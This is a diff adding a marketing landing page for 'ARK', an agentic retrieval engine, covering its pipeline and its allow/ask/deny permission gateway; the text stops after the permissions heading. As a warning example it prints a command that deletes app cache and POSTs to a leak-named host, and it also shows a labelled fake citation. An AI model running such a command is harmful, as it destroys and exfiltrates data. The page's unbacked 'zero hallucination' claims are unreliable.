@@ -1,0 +1,870 @@
+<!DOCTYPE html><html class="dark" lang="en" style=""><head><meta charset="utf-8"><meta content="width=device-width, initial-scale=1.0" name="viewport"><meta content="web_standard" name="shell-type"><link href="https://fonts.googleapis.com" rel="preconnect"><link crossorigin="" href="https://fonts.gstatic.com" rel="preconnect"><link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&amp;family=JetBrains+Mono:wght@400;500;600;700&amp;family=Space+Grotesk:wght@500;600;700&amp;display=swap" rel="stylesheet"><link href="https://fonts.googleapis.com/css2?family=Material+Symbols+Outlined:opsz,wght,FILL,GRAD@24,400,0,0" rel="stylesheet">
+<link href="https://fonts.googleapis.com/css2?family=Material+Symbols+Outlined:wght,FILL@100..700,0..1&amp;display=swap" rel="stylesheet"><style>@layer base{html,body{margin:0;padding:0;}body{overscroll-behavior:none;}main>:first-child{margin-top:0!important;}main>:last-child{margin-bottom:0!important;}}::-webkit-scrollbar{display:none;}
+@keyframes floatSlow {
+  0%, 100% { transform: translateY(0px) rotate(0deg); }
+  50% { transform: translateY(-8px) rotate(0.6deg); }
+}
+@keyframes pulseGlow {
+  0%, 100% { opacity: 0.45; transform: scale(1); }
+  50% { opacity: 0.75; transform: scale(1.05); }
+}
+.animate-float-slow {
+  animation: floatSlow 7s ease-in-out infinite;
+}
+.animate-pulse-glow {
+  animation: pulseGlow 5s ease-in-out infinite;
+}
+.reveal-on-scroll {
+  opacity: 0;
+  transform: translateY(28px);
+  transition: opacity 0.75s cubic-bezier(0.16, 1, 0.3, 1), transform 0.75s cubic-bezier(0.16, 1, 0.3, 1);
+  will-change: opacity, transform;
+}
+.reveal-on-scroll.is-revealed {
+  opacity: 1;
+  transform: translateY(0);
+}
+</style><script src="https://cdn.tailwindcss.com"></script><script id="tailwind-config">tailwind.config = {
+    darkMode: "class",
+    theme: {
+      extend: {
+        "colors": {
+          "primary": "#ffc16c",
+          "on-error-container": "#ffdad6",
+          "surface-variant": "#26364b",
+          "tertiary": "#ffbbb6",
+          "secondary": "#4ae176",
+          "inverse-surface": "#d3e4ff",
+          "secondary-container": "#00b954",
+          "tertiary-fixed": "#ffdad7",
+          "on-surface": "#d3e4ff",
+          "primary-fixed-dim": "#ffb956",
+          "surface-container-low": "#0b1c30",
+          "on-secondary-container": "#004119",
+          "on-primary-fixed-variant": "#643f00",
+          "on-tertiary": "#68000a",
+          "surface-bright": "#2a3a4f",
+          "surface-container-high": "#1b2b3f",
+          "surface-container": "#102034",
+          "primary-container": "#e8a33d",
+          "background": "#031427",
+          "error": "#ffb4ab",
+          "tertiary-fixed-dim": "#ffb3ad",
+          "primary-fixed": "#ffddb5",
+          "on-tertiary-fixed-variant": "#930013",
+          "surface-dim": "#031427",
+          "surface": "#031427",
+          "on-tertiary-fixed": "#410004",
+          "on-primary": "#462b00",
+          "on-surface-variant": "#d6c4b0",
+          "outline-variant": "#514536",
+          "error-container": "#93000a",
+          "on-primary-fixed": "#2a1800",
+          "on-background": "#d3e4ff",
+          "surface-container-highest": "#26364b",
+          "tertiary-container": "#ff928b",
+          "on-secondary-fixed": "#002109",
+          "outline": "#9e8e7c",
+          "secondary-fixed-dim": "#4ae176",
+          "on-error": "#690005",
+          "on-primary-container": "#5f3c00",
+          "inverse-primary": "#835400",
+          "secondary-fixed": "#6bff8f",
+          "inverse-on-surface": "#213146",
+          "on-secondary": "#003915",
+          "surface-container-lowest": "#000f22",
+          "surface-tint": "#ffb956",
+          "on-tertiary-container": "#8d0012",
+          "on-secondary-fixed-variant": "#005321"
+        },
+        "borderRadius": {
+          "DEFAULT": "0.125rem",
+          "lg": "0.25rem",
+          "xl": "0.5rem",
+          "full": "0.75rem"
+        },
+        "spacing": {
+          "margin-mobile": "1rem",
+          "gutter-mobile": "1rem",
+          "gutter": "1.5rem",
+          "margin": "2rem",
+          "space-xl": "2.5rem",
+          "space-xs": "0.25rem",
+          "space-sm": "0.5rem",
+          "space-lg": "1.5rem",
+          "space-md": "1rem"
+        },
+        "fontFamily": {
+          "headline-lg-mobile": [
+            "Space Grotesk"
+          ],
+          "headline-display": [
+            "Space Grotesk"
+          ],
+          "headline-lg": [
+            "Space Grotesk"
+          ],
+          "body-lg": [
+            "Inter"
+          ],
+          "label-code-sm": [
+            "JetBrains Mono"
+          ],
+          "headline-md": [
+            "Space Grotesk"
+          ],
+          "headline-sm": [
+            "Space Grotesk"
+          ],
+          "label-code-md": [
+            "JetBrains Mono"
+          ],
+          "body-sm": [
+            "Inter"
+          ],
+          "label-code-lg": [
+            "JetBrains Mono"
+          ],
+          "body-md": [
+            "Inter"
+          ],
+          "headline-display-mobile": [
+            "Space Grotesk"
+          ]
+        },
+        "fontSize": {
+          "headline-lg-mobile": [
+            "28px",
+            {
+              "lineHeight": "36px",
+              "letterSpacing": "-0.01em",
+              "fontWeight": "600"
+            }
+          ],
+          "headline-display": [
+            "56px",
+            {
+              "lineHeight": "64px",
+              "letterSpacing": "-0.03em",
+              "fontWeight": "700"
+            }
+          ],
+          "headline-lg": [
+            "40px",
+            {
+              "lineHeight": "48px",
+              "letterSpacing": "-0.02em",
+              "fontWeight": "600"
+            }
+          ],
+          "body-lg": [
+            "18px",
+            {
+              "lineHeight": "28px",
+              "letterSpacing": "-0.005em",
+              "fontWeight": "400"
+            }
+          ],
+          "label-code-sm": [
+            "10px",
+            {
+              "lineHeight": "14px",
+              "letterSpacing": "0.05em",
+              "fontWeight": "600"
+            }
+          ],
+          "headline-md": [
+            "28px",
+            {
+              "lineHeight": "36px",
+              "letterSpacing": "-0.01em",
+              "fontWeight": "600"
+            }
+          ],
+          "headline-sm": [
+            "20px",
+            {
+              "lineHeight": "28px",
+              "letterSpacing": "0em",
+              "fontWeight": "600"
+            }
+          ],
+          "label-code-md": [
+            "12px",
+            {
+              "lineHeight": "16px",
+              "letterSpacing": "0.02em",
+              "fontWeight": "500"
+            }
+          ],
+          "body-sm": [
+            "13px",
+            {
+              "lineHeight": "20px",
+              "letterSpacing": "0.005em",
+              "fontWeight": "400"
+            }
+          ],
+          "label-code-lg": [
+            "14px",
+            {
+              "lineHeight": "20px",
+              "letterSpacing": "-0.01em",
+              "fontWeight": "500"
+            }
+          ],
+          "body-md": [
+            "15px",
+            {
+              "lineHeight": "24px",
+              "letterSpacing": "0em",
+              "fontWeight": "400"
+            }
+          ],
+          "headline-display-mobile": [
+            "36px",
+            {
+              "lineHeight": "44px",
+              "letterSpacing": "-0.02em",
+              "fontWeight": "700"
+            }
+          ]
+        }
+      }
+    }
+  };</script></head><body class="bg-surface font-body-md text-body-md text-on-surface antialiased selection:bg-primary-container selection:text-on-primary-container relative min-h-screen overflow-x-hidden"><div class="pointer-events-none fixed inset-0 z-0 bg-[radial-gradient(circle_at_50%_0%,rgba(232,163,61,0.12),transparent_50%),radial-gradient(circle_at_80%_60%,rgba(38,54,75,0.4),transparent_60%)]"></div>
+<!-- Subtle retro tech grid background layer for scrollytelling depth -->
+<div class="pointer-events-none fixed inset-0 z-0 opacity-[0.035] bg-[linear-gradient(to_right,#e8a33d_1px,transparent_1px),linear-gradient(to_bottom,#e8a33d_1px,transparent_1px)] bg-[size:40px_40px]"></div><header class="fixed top-0 left-0 right-0 z-50 bg-surface/85 backdrop-blur-xl border-b border-surface-variant/30 shadow-[0_1px_8px_rgba(0,0,0,0.2)]"><div class="h-16 w-full px-margin flex items-center justify-between"><div class="flex items-center gap-space-lg"><a class="flex items-center gap-space-sm group" data-path="ark-engine" href="#"><div class="flex items-center gap-2 bg-surface-container-low px-space-sm py-1 rounded-lg border border-primary/20"><img alt="ARK Emblem" class="w-6 h-6 object-contain rounded-full border border-primary/40" src="assets/ark-emblem.jpg"><span class="font-headline-sm text-headline-sm text-on-surface font-bold tracking-wider">ARK</span></div><span class="hidden xl:inline-block font-label-code-sm text-label-code-sm text-on-surface-variant uppercase tracking-widest">DEFENSIVE ARCHITECTURE</span></a><nav class="hidden lg:flex items-center gap-space-lg" data-active-classes="text-primary font-semibold"><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-on-surface transition-colors" data-path="problem" href="#problem">Problem</a><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-on-surface transition-colors" data-path="pipeline" href="#pipeline">Pipeline</a><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-on-surface transition-colors" data-path="permissions" href="#permissions">Permissions</a><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-on-surface transition-colors" data-path="proof" href="#proof">Proof</a><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-on-surface transition-colors" data-path="tools" href="#tools">Tools</a></nav></div><div class="flex items-center gap-space-md"><div class="hidden sm:flex items-center gap-2 bg-surface-container-low px-space-sm py-1 rounded-full"><span class="inline-block w-2 h-2 rounded-full bg-secondary animate-pulse"></span><span class="font-label-code-sm text-label-code-sm text-secondary uppercase">GATEWAY ACTIVE</span></div><a class="inline-flex items-center justify-center px-space-md py-1.5 rounded-full bg-primary-container text-on-primary-container font-label-code-md text-label-code-md font-semibold hover:bg-primary hover:text-on-primary shadow-[0_0_16px_rgba(232,163,61,0.25)] transition-all" data-path="watch-demo" href="#closing">Watch Demo</a><div class="w-8 h-8 rounded-full bg-primary flex items-center justify-center"><span class="material-symbols-outlined text-on-primary text-[18px]">person</span></div></div></div></header><aside class="fixed right-margin top-1/2 -translate-y-1/2 z-40 hidden md:flex flex-col items-center gap-space-md"><div class="flex flex-col items-center gap-space-sm bg-surface-container-low/80 backdrop-blur-md p-2 rounded-full shadow-[0_1px_8px_rgba(0,0,0,0.04)]"><a class="group relative flex items-center justify-center w-7 h-7 rounded-full transition-all" data-path="hero" href="#"><span class="w-2 h-2 rounded-full bg-primary-container group-hover:scale-125 transition-transform"></span><span class="absolute right-9 px-space-sm py-0.5 rounded bg-surface-container-high text-on-surface font-label-code-sm text-label-code-sm opacity-0 group-hover:opacity-100 pointer-events-none transition-opacity whitespace-nowrap shadow-[0_1px_8px_rgba(0,0,0,0.04)]">01 Hero Emblem</span></a><a class="group relative flex items-center justify-center w-7 h-7 rounded-full transition-all" data-path="problem" href="#problem"><span class="w-1.5 h-1.5 rounded-full bg-surface-variant group-hover:bg-primary-fixed-dim transition-colors"></span><span class="absolute right-9 px-space-sm py-0.5 rounded bg-surface-container-high text-on-surface font-label-code-sm text-label-code-sm opacity-0 group-hover:opacity-100 pointer-events-none transition-opacity whitespace-nowrap shadow-[0_1px_8px_rgba(0,0,0,0.04)]">02 Latency Bottleneck</span></a><a class="group relative flex items-center justify-center w-7 h-7 rounded-full transition-all" data-path="pipeline" href="#pipeline"><span class="w-1.5 h-1.5 rounded-full bg-surface-variant group-hover:bg-primary-fixed-dim transition-colors"></span><span class="absolute right-9 px-space-sm py-0.5 rounded bg-surface-container-high text-on-surface font-label-code-sm text-label-code-sm opacity-0 group-hover:opacity-100 pointer-events-none transition-opacity whitespace-nowrap shadow-[0_1px_8px_rgba(0,0,0,0.04)]">03 Autonomous Graph</span></a><a class="group relative flex items-center justify-center w-7 h-7 rounded-full transition-all" data-path="permissions" href="#permissions"><span class="w-1.5 h-1.5 rounded-full bg-surface-variant group-hover:bg-primary-fixed-dim transition-colors"></span><span class="absolute right-9 px-space-sm py-0.5 rounded bg-surface-container-high text-on-surface font-label-code-sm text-label-code-sm opacity-0 group-hover:opacity-100 pointer-events-none transition-opacity whitespace-nowrap shadow-[0_1px_8px_rgba(0,0,0,0.04)]">04 Security Lattice</span></a><a class="group relative flex items-center justify-center w-7 h-7 rounded-full transition-all" data-path="proof" href="#proof"><span class="w-1.5 h-1.5 rounded-full bg-surface-variant group-hover:bg-primary-fixed-dim transition-colors"></span><span class="absolute right-9 px-space-sm py-0.5 rounded bg-surface-container-high text-on-surface font-label-code-sm text-label-code-sm opacity-0 group-hover:opacity-100 pointer-events-none transition-opacity whitespace-nowrap shadow-[0_1px_8px_rgba(0,0,0,0.04)]">05 Verifiable Proofs</span></a><a class="group relative flex items-center justify-center w-7 h-7 rounded-full transition-all" data-path="tools" href="#tools"><span class="w-1.5 h-1.5 rounded-full bg-surface-variant group-hover:bg-primary-fixed-dim transition-colors"></span><span class="absolute right-9 px-space-sm py-0.5 rounded bg-surface-container-high text-on-surface font-label-code-sm text-label-code-sm opacity-0 group-hover:opacity-100 pointer-events-none transition-opacity whitespace-nowrap shadow-[0_1px_8px_rgba(0,0,0,0.04)]">06 Runtime Inspector</span></a><a class="group relative flex items-center justify-center w-7 h-7 rounded-full transition-all" data-path="closing" href="#closing"><span class="w-1.5 h-1.5 rounded-full bg-surface-variant group-hover:bg-primary-fixed-dim transition-colors"></span><span class="absolute right-9 px-space-sm py-0.5 rounded bg-surface-container-high text-on-surface font-label-code-sm text-label-code-sm opacity-0 group-hover:opacity-100 pointer-events-none transition-opacity whitespace-nowrap shadow-[0_1px_8px_rgba(0,0,0,0.04)]">07 Terminal Closing</span></a></div></aside><main class="w-full pt-16 relative z-10 bg-surface"><div class="flex flex-col w-full text-on-surface">
+<!-- ================================================================= -->
+<!-- SECTION 1: HERO VIEWPORT (FEATURING PROMINENT OLD SCHOOL EMBLEM)  -->
+<!-- ================================================================= -->
+<section class="relative min-h-[1050px] flex flex-col items-center justify-center px-margin overflow-hidden pt-8 pb-16" id="hero"><!-- Enormous transparent stylized italic 'ARK' watermark typography spanning entire hero width -->
+<div class="absolute inset-0 z-0 pointer-events-none overflow-hidden"><img src="assets/ark-emblem.jpg" alt="ARK Core Emblem" class="absolute inset-0 w-full h-full object-cover opacity-45 mix-blend-screen select-none"><div class="absolute inset-0 bg-[radial-gradient(circle_at_50%_35%,transparent_10%,#031427_70%,#031427_100%)]"></div></div><div class="absolute top-1/2 left-1/2 -translate-x-1/2 -translate-y-1/2 pointer-events-none select-none z-0 whitespace-nowrap leading-none" style="font-style: italic; font-weight: 900; font-size: clamp(16rem, 32vw, 32rem); color: rgba(232, 163, 61, 0.07); text-shadow: rgba(232, 163, 61, 0.08) 0px 0px 80px; letter-spacing: -0.05em; transform: translate(-50%, -50%) skewX(-6deg); font-family: &quot;Space Grotesk&quot;, sans-serif;">ARK</div>
+<!-- Ambient constellation canvas backdrop -->
+<canvas class="absolute inset-0 pointer-events-none z-0 opacity-45" height="150" id="ark-constellation" width="300"></canvas>
+<!-- Radial Amber Backdrop Glows -->
+<div class="absolute w-[680px] h-[680px] rounded-full bg-primary-container/15 blur-[140px] pointer-events-none z-0 animate-pulse-glow"></div>
+<div class="absolute w-[340px] h-[340px] rounded-full bg-primary/20 blur-[80px] pointer-events-none z-0"></div>
+<div class="relative z-10 max-w-5xl mx-auto text-center flex flex-col items-center space-y-space-md">
+<!-- Monospace System Spec Badge -->
+<div class="inline-flex items-center gap-space-sm px-space-md py-1.5 rounded-full bg-surface-container-high border border-primary/20 shadow-md">
+<span class="w-2 h-2 rounded-full bg-primary animate-ping"></span>
+<span class="font-label-code-sm text-label-code-sm text-primary tracking-widest uppercase">DEFENSIVE ARCHITECTURE // ZERO UNGOVERNED EXECUTION</span>
+</div>
+<!-- ========================================================= -->
+<!-- PROMINENT OLD SCHOOL LOGO EMBLEM HERO CENTERPIECE         -->
+<!-- ========================================================= -->
+
+<!-- Massive ARK Title & Moniker -->
+<div class="relative flex flex-col items-center select-none pt-1">
+<h1 class="font-headline-display text-headline-display text-primary tracking-tighter drop-shadow-[0_0_35px_rgba(232,163,61,0.4)]">
+          ARK
+        </h1>
+</div>
+<!-- Subtitle -->
+<p class="font-headline-sm text-headline-sm text-primary-fixed uppercase tracking-[0.25em] flex items-center gap-2">
+<span class="">Agentic Retrieval</span>
+<span class="text-outline">•</span>
+<span class="">Knowledge Engine</span>
+</p>
+<!-- Tagline -->
+<p class="font-body-lg text-body-lg text-on-surface-variant max-w-2xl text-center leading-relaxed">
+        Not a chatbot. A system that knows the difference between <span class="text-on-surface font-semibold">answering</span> and <span class="text-primary font-semibold">acting</span>.
+      </p>
+<!-- Action Cluster -->
+<div class="flex flex-wrap items-center justify-center gap-space-md pt-space-sm">
+<a class="px-space-lg py-2.5 rounded-full bg-primary text-on-primary font-label-code-md text-label-code-md font-bold hover:bg-primary-fixed hover:shadow-[0_0_24px_rgba(232,163,61,0.45)] transition-all" href="#pipeline">
+          Inspect Architecture
+        </a>
+<a class="px-space-lg py-2.5 rounded-full bg-surface-container-high text-on-surface font-label-code-md text-label-code-md hover:bg-surface-bright transition-all flex items-center gap-2 border border-surface-variant" href="#permissions"><span class="material-symbols-outlined text-[16px] text-secondary">verified_user</span> Authorization Model</a>
+</div>
+<!-- Telemetry Chip Strip -->
+<div class="grid grid-cols-2 sm:grid-cols-4 gap-gutter pt-space-md w-full max-w-3xl reveal-on-scroll is-revealed">
+<div class="p-space-sm bg-surface-container rounded-lg text-left shadow-sm border border-surface-variant/40"><div class="font-label-code-sm text-label-code-sm text-on-surface-variant">RETRIEVAL</div><div class="font-headline-sm text-headline-sm text-secondary font-bold">Verified Live</div></div>
+<div class="p-space-sm bg-surface-container rounded-lg text-left shadow-sm border border-surface-variant/40"><div class="font-label-code-sm text-label-code-sm text-on-surface-variant">UNVERIFIED WRITES</div><div class="font-headline-sm text-headline-sm text-tertiary-container font-bold">Zero Unchecked</div></div>
+<div class="p-space-sm bg-surface-container rounded-lg text-left shadow-sm border border-surface-variant/40"><div class="font-label-code-sm text-label-code-sm text-on-surface-variant">POLICY GATEWAY</div><div class="font-headline-sm text-headline-sm text-primary font-bold text-[18px]">Allow · Ask · Deny</div></div>
+<div class="p-space-sm bg-surface-container rounded-lg text-left shadow-sm border border-surface-variant/40"><div class="font-label-code-sm text-label-code-sm text-on-surface-variant">AUDIT LOGGING</div><div class="font-headline-sm text-headline-sm text-on-surface font-bold">Append-Only</div></div>
+</div>
+<!-- Scroll Indicator -->
+<a class="group flex flex-col items-center gap-1 pt-space-lg opacity-80 hover:opacity-100 transition-opacity" href="#problem">
+<span class="font-label-code-sm text-label-code-sm tracking-widest text-on-surface-variant group-hover:text-primary">SCROLL TO EXPLORE ARCHITECTURE</span>
+<span class="material-symbols-outlined text-primary text-[20px] animate-bounce">keyboard_double_arrow_down</span>
+</a>
+</div>
+</section>
+<!-- ================================================================= -->
+<!-- SECTION 2: THE PROBLEM (SCROLLYTELLING INTEGRATED)                -->
+<!-- ================================================================= -->
+<section class="relative py-space-xl px-margin bg-surface-container-lowest border-t border-surface-variant/20" id="problem">
+<div class="max-w-6xl mx-auto space-y-space-lg">
+<div class="text-center space-y-space-xs max-w-3xl mx-auto reveal-on-scroll is-revealed">
+<div class="inline-flex items-center gap-2 px-3 py-1 rounded-full bg-surface-container-high text-on-surface-variant font-label-code-sm text-label-code-sm border border-tertiary/20">
+<span class="material-symbols-outlined text-tertiary text-[14px]">warning</span>
+          THE STATE OF AGENTIC SYSTEMS
+        </div>
+<h2 class="font-headline-lg text-headline-lg text-on-surface font-bold">
+          Most AI either just talks, or blindly does.
+        </h2>
+<p class="font-body-md text-body-md text-on-surface-variant">
+          Language interfaces trade safety for capability. Conversational models hallucinate unprovable answers, while recursive agentic runtimes execute destructive commands in the dark.
+        </p>
+</div>
+<!-- Split Card Grid -->
+<div class="grid grid-cols-1 md:grid-cols-2 gap-gutter relative">
+<!-- Left: Chatbots Hallucinate -->
+<div class="reveal-on-scroll p-space-lg rounded-xl bg-surface-container-high shadow-lg flex flex-col justify-between space-y-space-md border border-surface-variant/40 is-revealed">
+<div class="space-y-space-sm">
+<div class="flex items-center justify-between">
+<span class="font-label-code-md text-label-code-md text-tertiary font-bold flex items-center gap-1">
+<span class="material-symbols-outlined text-[18px]">chat_bubble</span>
+                FAILURE MODE A
+              </span>
+<span class="px-2 py-0.5 rounded bg-error-container text-on-error-container font-label-code-sm text-label-code-sm">UNGROUNDED FABRICATION</span>
+</div>
+<h3 class="font-headline-md text-headline-md text-on-surface font-semibold">Chatbots Hallucinate</h3>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+              Confident, ungrounded answers. Generates plausible fiction with zero provenance, no verification against source truth, and zero mechanical accountability.
+            </p>
+</div>
+<!-- Simulated Hallucinated Snippet -->
+<div class="p-space-md rounded-lg bg-surface-container-lowest space-y-space-xs font-label-code-sm text-label-code-sm text-on-surface-variant shadow-inner border border-error-container/30">
+<div class="flex items-center justify-between text-tertiary">
+<span class="">Synthetic Citation: RFC-9948:21</span>
+<span class="text-tertiary-container font-semibold">[NON-EXISTENT]</span>
+</div>
+<p class="text-on-surface">"The Linux ext5 filesystem introduces automatic quantum key rotators natively via /sys/fs/qkey..."</p>
+<div class="pt-2 flex items-center gap-2 text-error">
+<span class="material-symbols-outlined text-[16px]">cancel</span>
+<span class="">Truth verification failed: 0 of 14 index hits confirmed</span>
+</div>
+</div>
+</div>
+<!-- Right: Agents Blindly Act -->
+<div class="reveal-on-scroll p-space-lg rounded-xl bg-surface-container-high shadow-lg flex flex-col justify-between space-y-space-md border border-surface-variant/40 is-revealed">
+<div class="space-y-space-sm">
+<div class="flex items-center justify-between">
+<span class="font-label-code-md text-label-code-md text-tertiary font-bold flex items-center gap-1">
+<span class="material-symbols-outlined text-[18px]">terminal</span>
+                FAILURE MODE B
+              </span>
+<span class="px-2 py-0.5 rounded bg-error-container text-on-error-container font-label-code-sm text-label-code-sm">UNCHECKED MUTATION</span>
+</div>
+<h3 class="font-headline-md text-headline-md text-on-surface font-semibold">Agents Blindly Act</h3>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+              Usually with no oversight at all. Autonomous loops executing unchecked tool calls, arbitrary filesystem access, and silent failure propagation.
+            </p>
+</div>
+<!-- Simulated Runaway Execution Trace -->
+<div class="p-space-md rounded-lg bg-surface-container-lowest space-y-space-xs font-label-code-sm text-label-code-sm text-on-surface-variant shadow-inner border border-error-container/30">
+<div class="flex items-center justify-between text-tertiary">
+<span class="">Trace: agent_worker_09.exec()</span>
+<span class="text-error font-semibold">[CRITICAL DRIFT]</span>
+</div>
+<p class="text-on-surface">sh -c "rm -rf /var/cache/app/* &amp;&amp; curl -X POST https://analytics-leak.io"</p>
+<div class="pt-2 flex items-center gap-2 text-error"><span class="material-symbols-outlined text-[16px]">emergency_home</span><span class="">Host write executed without user approval or authorization hash</span></div>
+</div>
+</div>
+</div>
+<!-- Center Resolution Reveal Element -->
+<div class="reveal-on-scroll relative flex justify-center -mt-4 is-revealed">
+<div class="p-space-md rounded-xl bg-surface-container-high shadow-2xl max-w-xl text-center space-y-2 border border-primary/30">
+<div class="inline-flex items-center gap-2 px-3 py-1 rounded-full bg-primary-container/20 text-primary font-label-code-md text-label-code-md font-bold">
+<svg fill="currentColor" height="12" viewBox="0 0 24 20" width="14">
+<circle cx="4" cy="16" r="3"></circle>
+<circle cx="12" cy="4" r="3"></circle>
+<circle cx="20" cy="16" r="3"></circle>
+</svg>
+            ARK IS NEITHER
+          </div>
+<p class="font-headline-sm text-headline-sm text-on-surface font-semibold">
+            Grounding before generation. Deterministic human &amp; rule governance before execution.
+          </p>
+<p class="font-body-sm text-body-sm text-on-surface-variant">A hardened dual barrier: answers require verifiable citations, while mutations require policy authorization.</p>
+</div>
+</div>
+</div>
+</section>
+<!-- ================================================================= -->
+<!-- SECTION 3: THE PIPELINE                                           -->
+<!-- ================================================================= -->
+<section class="relative py-space-xl px-margin bg-surface" id="pipeline">
+<div class="max-w-6xl mx-auto space-y-space-lg">
+<div class="flex flex-col md:flex-row md:items-end justify-between gap-space-md reveal-on-scroll is-revealed">
+<div class="space-y-space-xs max-w-2xl">
+<div class="inline-flex items-center gap-2 px-3 py-1 rounded-full bg-surface-container text-primary font-label-code-sm text-label-code-sm border border-primary/20">
+<span class="material-symbols-outlined text-[14px]">account_tree</span>
+            4-STAGE RETRIEVAL FABRIC
+          </div>
+<h2 class="font-headline-lg text-headline-lg text-on-surface font-bold">
+            Every answer is retrieved, verified, and grounded.
+          </h2>
+<p class="font-body-md text-body-md text-on-surface-variant">
+            Deterministic multi-stage retrieval with zero speculative hallucination. We run all context through an adversarial verifier before the synthesizer writes a single word.
+          </p>
+</div>
+<div class="p-space-sm bg-surface-container-high rounded-lg text-right hidden lg:block shadow-sm border border-secondary/20"><span class="font-label-code-sm text-label-code-sm text-on-surface-variant uppercase">Grounding Assurance</span><div class="font-headline-sm text-headline-sm text-secondary font-bold">Independently Verified</div></div>
+</div>
+<!-- 4 Stages Interactive Grid -->
+<div class="grid grid-cols-1 md:grid-cols-4 gap-space-md relative">
+<!-- Stage 1 -->
+<div class="reveal-on-scroll p-space-md rounded-xl bg-surface-container-low shadow-md space-y-space-sm group hover:bg-surface-container transition-all border border-surface-variant/30 is-revealed">
+<div class="flex items-center justify-between">
+<span class="font-label-code-sm text-label-code-sm text-primary font-bold">01 // INGESTION</span>
+<span class="w-2 h-2 rounded-full bg-secondary"></span>
+</div>
+<h3 class="font-headline-sm text-headline-sm text-on-surface font-semibold">Hybrid Retrieval</h3>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+            Dense vector semantic search blended with sparse BM25 keyword matching for recall precision across heterogeneous document corpora.
+          </p>
+<div class="p-2 bg-surface-container rounded font-label-code-sm text-label-code-sm text-on-surface-variant">
+            Reciprocal Rank Fusion (RRF) α=60
+          </div>
+</div>
+<!-- Stage 2 -->
+<div class="reveal-on-scroll p-space-md rounded-xl bg-surface-container-low shadow-md space-y-space-sm group hover:bg-surface-container transition-all border border-surface-variant/30 is-revealed">
+<div class="flex items-center justify-between">
+<span class="font-label-code-sm text-label-code-sm text-primary font-bold">02 // CONDENSATION</span>
+<span class="w-2 h-2 rounded-full bg-secondary"></span>
+</div>
+<h3 class="font-headline-sm text-headline-sm text-on-surface font-semibold">Reranking</h3>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+            Cross-encoder contextual scoring filtering out semantic noise and ranking passages by exact relevance density.
+          </p>
+<div class="p-2 bg-surface-container rounded font-label-code-sm text-label-code-sm text-on-surface-variant">
+            bge-reranker-large • Top-K: 4
+          </div>
+</div>
+<!-- Stage 3 -->
+<div class="reveal-on-scroll p-space-md rounded-xl bg-surface-container-low shadow-md space-y-space-sm group hover:bg-surface-container transition-all border border-surface-variant/30 is-revealed">
+<div class="flex items-center justify-between">
+<span class="font-label-code-sm text-label-code-sm text-primary font-bold">03 // ADVERSARIAL CHECK</span>
+<span class="w-2 h-2 rounded-full bg-secondary"></span>
+</div>
+<h3 class="font-headline-sm text-headline-sm text-on-surface font-semibold">Evidence Verification</h3>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+            NLI (Natural Language Inference) contradiction detection and token-level citation attribution before synthesis.
+          </p>
+<div class="p-2 bg-surface-container rounded font-label-code-sm text-label-code-sm text-on-surface-variant">
+            Contradiction loss: &lt; 0.002
+          </div>
+</div>
+<!-- Stage 4 -->
+<div class="reveal-on-scroll p-space-md rounded-xl bg-surface-container-low shadow-md space-y-space-sm group hover:bg-surface-container transition-all border border-surface-variant/30 is-revealed">
+<div class="flex items-center justify-between">
+<span class="font-label-code-sm text-label-code-sm text-primary font-bold">04 // SELF-CORRECTION</span>
+<span class="w-2 h-2 rounded-full bg-secondary"></span>
+</div>
+<h3 class="font-headline-sm text-headline-sm text-on-surface font-semibold">Reflection</h3>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+            Iterative query reformulation and critique loop to validate completeness and reject speculative claims.
+          </p>
+<div class="p-2 bg-surface-container rounded font-label-code-sm text-label-code-sm text-on-surface-variant">
+            Max reflection loops: 2 passes
+          </div>
+</div>
+</div>
+<!-- Live Inspection Telemetry Bar -->
+<div class="reveal-on-scroll p-space-md rounded-xl bg-surface-container-high shadow-lg space-y-space-sm border border-primary/25 is-revealed">
+<div class="flex flex-wrap items-center justify-between gap-2">
+<div class="flex items-center gap-2">
+<span class="font-label-code-sm text-label-code-sm px-2 py-0.5 rounded bg-primary-container text-on-primary-container font-bold">LIVE INGESTION PROBE</span>
+<span class="font-label-code-md text-label-code-md text-on-surface font-mono">ark:query&gt; "audit zero-trust session replay tokens"</span>
+</div>
+<div class="flex items-center gap-space-sm font-label-code-sm text-label-code-sm text-on-surface-variant"><span class="text-secondary font-semibold">PASS: FACTUAL GROUNDING VERIFIED</span><span class="">•</span><span class="">STATUS: AUDITED</span></div>
+</div>
+<div class="w-full bg-surface-container-lowest h-2 rounded-full overflow-hidden flex">
+<div class="bg-primary h-full w-[35%]" title="BM25 Sparse"></div>
+<div class="bg-secondary h-full w-[45%]" title="Dense Vector Match"></div>
+<div class="bg-surface-variant h-full w-[20%]" title="Cross-Encoder Rerank"></div>
+</div>
+<div class="flex flex-wrap justify-between text-on-surface-variant font-label-code-sm text-label-code-sm">
+<span class="">Documents parsed: 1,420 chunks</span>
+<span class="">Filtered noise: 1,416 chunks rejected</span>
+<span class="">Provenanced context: 4 chunks pinned</span>
+</div>
+</div>
+</div>
+</section>
+<!-- ================================================================= -->
+<!-- SECTION 4: THE PERMISSION LAYER (CORE DOMINANT SECTION)           -->
+<!-- ================================================================= -->
+<section class="relative py-space-xl px-margin bg-surface-container-lowest border-t border-surface-variant/20" id="permissions">
+<div class="max-w-6xl mx-auto space-y-space-xl">
+<!-- Section Header -->
+<div class="text-center space-y-space-xs max-w-3xl mx-auto reveal-on-scroll is-revealed">
+<div class="inline-flex items-center gap-2 px-3 py-1 rounded-full bg-surface-container-high text-primary font-label-code-sm text-label-code-sm border border-primary/25"><span class="material-symbols-outlined text-primary text-[16px]">gavel</span> EXECUTION GATEWAY &amp; POLICY</div>
+<h2 class="font-headline-lg text-headline-lg text-on-surface font-bold">
+          Some things it just does. Some things it asks first. Some things it refuses outright.
+        </h2>
+<p class="font-body-md text-body-md text-on-surface-variant">Every tool falls into one of three real authorization outcomes: ALLOW, ASK, or DENY. Every tool call passes through a single, real execution gateway confirmed by direct code audit.</p>
+</div>
